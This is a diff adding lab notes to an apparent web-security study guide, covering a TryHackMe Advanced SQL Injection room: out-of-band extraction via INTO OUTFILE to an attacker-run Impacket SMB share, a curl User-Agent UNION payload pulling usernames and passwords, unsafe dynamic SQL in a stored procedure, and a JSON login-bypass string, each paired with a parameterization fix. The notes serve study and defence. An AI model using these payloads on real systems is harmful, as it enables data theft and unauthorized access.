@@ -292,6 +292,126 @@ Work each in the [Chaining playbook](../chaining/).
 - **HackerOne Hacktivity**, filter weakness **SQL Injection**, sort by bounty, read the impact and chain: https://hackerone.com/hacktivity
 - Note for each: what single parameter, what data, how they proved scale without dumping everything.
 
+## WEB1 lab notes: TryHackMe Advanced SQL Injection
+
+Lab notes from the TryHackMe Web Application Pentesting path, Injection Attacks module, Advanced SQL Injection room. This room moves past basic UNION-based extraction into four techniques that matter once a target has no visible error output, exposes an unexpected input location, or wraps the query in a stored procedure or structured-data parser.
+
+### Scenario 1: Out-of-band extraction over SMB when nothing comes back in-band
+
+The target's query gave no error output, no reflected results, and no UNION-compatible channel back to the attacker — so instead of reading data from the HTTP response, we made the database write its results to a file share we controlled, using MySQL's `SELECT ... INTO OUTFILE` and an Impacket SMB server as the out-of-band channel:
+
+```bash
+cd /opt/impacket/examples
+smbserver.py -smb2support -comment "My Logs Server" -debug logs /tmp
+```
+
+With the share listening, the injected payload closed the original string, terminated the statement, and wrote the result of a second `SELECT` to our UNC path:
+
+```sql
+1'; SELECT @@version INTO OUTFILE '\\\\10.48.93.173\\logs\\out.txt'; --
+```
+
+The Impacket listener confirmed the target reached out to us before we ever checked the file itself:
+
+```text
+[*] Incoming connection (10.48.131.75,50025)
+[*] AUTHENTICATE_MESSAGE (\,SQLI)
+[*] Connecting Share(2:logs)
+```
+
+A connection alone doesn't prove the extraction worked, so we confirmed by reading the file the SMB share actually wrote to disk:
+
+```bash
+cat /tmp/out.txt
+```
+
+`SELECT ... INTO OUTFILE` normally refuses to overwrite an existing file, so pulling a second value (`@@basedir`) meant writing to a second filename rather than reusing the first. The key thing this technique proves: an injection point with zero visible in-band signal is still fully exploitable as long as the database process can reach an attacker-controlled network destination — the vulnerability never depended on the response echoing anything back.
+
+### Scenario 2: UNION-based extraction through the User-Agent header, not a form field
+
+A completely different endpoint logged every request's `User-Agent` header into a database table and later displayed those logs — but it built both the `INSERT` and the `SELECT` by concatenating the raw header value straight into the query string:
+
+```php
+$userAgent = $_SERVER['HTTP_USER_AGENT'];
+$sql = "SELECT * FROM logs WHERE user_Agent = '$userAgent'";
+```
+
+Nothing about a `User-Agent` header looks like a web form input, which is exactly why this injection point was easy to miss — it required looking at the whole request, not just the form fields. We sent the injection as a header value with `curl`, which a scanner tuned only to URL parameters would never have tried:
+
+```bash
+curl -H "User-Agent: ' UNION SELECT username, password FROM user; # " \
+http://10.48.131.75/httpagent/
+```
+
+The first attempt at pulling a different table's data failed with a column-count mismatch, because the original query (`SELECT * FROM logs`) returned two columns (`id`, `user_Agent`) while our injected `SELECT` returned only one:
+
+```text
+The used SELECT statements have a different number of columns
+```
+
+Matching the column count fixed it — two columns in, two columns out, the second one carrying the value we actually wanted:
+
+```http
+User-Agent: ' UNION SELECT book_id, flag FROM books WHERE book_id=1; #
+```
+
+```text
+id: 1
+user_Agent: THM{HELLO}
+```
+
+### Scenario 3: unsafe dynamic SQL inside a stored procedure
+
+A stored procedure looked, at a glance, like the kind of abstraction that should be safe — business logic lives inside the database, not scattered across application code. The actual procedure built its query the same unsafe way any application-layer code would:
+
+```sql
+CREATE PROCEDURE sp_getUserData
+    @username NVARCHAR(50)
+AS
+BEGIN
+    DECLARE @sql NVARCHAR(4000)
+    SET @sql = 'SELECT * FROM users WHERE username = '''
+               + @username + ''''
+    EXEC(@sql)
+END
+```
+
+The procedure concatenates `@username` directly into a dynamic SQL string and then executes that string with `EXEC`, which means anything the caller passes as `@username` can restructure the query exactly as if the concatenation had happened in application code. The lesson from this one scenario alone: a stored procedure is a packaging choice, not a security boundary — the same dynamic-SQL-via-concatenation vulnerability lives inside it unless the procedure itself uses parameter binding (`sp_executesql` with bound parameters) instead of string concatenation plus `EXEC`.
+
+### Scenario 4: JSON-sourced values reaching the same unsafe query
+
+The last variant took its untrusted input from a parsed JSON body instead of a URL parameter, header, or form field:
+
+```json
+{
+  "username": "admin' OR '1'='1--",
+  "password": "password"
+}
+```
+
+Once the application extracted `username` from the parsed JSON, it was concatenated into a query exactly like any other source:
+
+```sql
+SELECT * FROM users
+WHERE username = 'admin' OR '1'='1--'
+AND password = 'password';
+```
+
+Parsing JSON (or XML) safely into native values doesn't sanitize those values for SQL — the parser's job ends at producing a string, and whatever happens to that string afterward determines whether it's safe. The fix, as in every scenario above, is identical regardless of where the value originated: bind it as a parameter rather than concatenating it into the query text.
+
+### Root cause and the fix for each
+
+| Scenario | Root cause | Fix |
+|---|---|---|
+| OOB via SMB | No in-band signal, but still string-concatenated SQL reaching `INTO OUTFILE` | Parameterized queries; OOB channels only matter because the underlying injection is still present |
+| HTTP header (User-Agent) injection | Raw `$_SERVER['HTTP_USER_AGENT']` concatenated into both an INSERT and a SELECT | Parameterize every query that touches header-derived data, not just form-derived data |
+| Stored procedure | Dynamic SQL built via string concatenation inside `EXEC()` | Use `sp_executesql` with bound parameters instead of `EXEC` on a concatenated string |
+| JSON-sourced input | Parsed JSON values concatenated into SQL with no further validation | Treat every parsed value as untrusted regardless of source format; bind, don't concatenate |
+
+### Overall lesson
+
+All four scenarios reduce to the exact same root cause as the general topic above — untrusted data crossing from the data part of a query into the code part — and differ only in *where* that untrusted data entered (a URL parameter, an HTTP header, a stored-procedure parameter, a JSON field) and *how* the result was retrieved (in-band, or out-of-band over SMB). Neither the input's source nor the database's packaging (raw query vs. stored procedure) changes whether concatenation is safe. Parameterized queries are the one fix that closes every variant at once, because they remove the actual vulnerability rather than one specific path into it.
+
 ## Revision questions
 
 1. What crosses from the data part into the code part in an SQL injection?
@@ -299,3 +419,5 @@ Work each in the [Chaining playbook](../chaining/).
 3. Name the four questions in the mental model.
 4. Why does "no visible error" not mean "not vulnerable"?
 5. Why can't table and column names be fixed with parameters, and what do you use instead?
+6. Why can a keyword blacklist be bypassed with mixed case or inline comments, when a parameterized query can't be bypassed the same way?
+7. Why does a time-based blind technique work even when a boolean-based oracle isn't available?
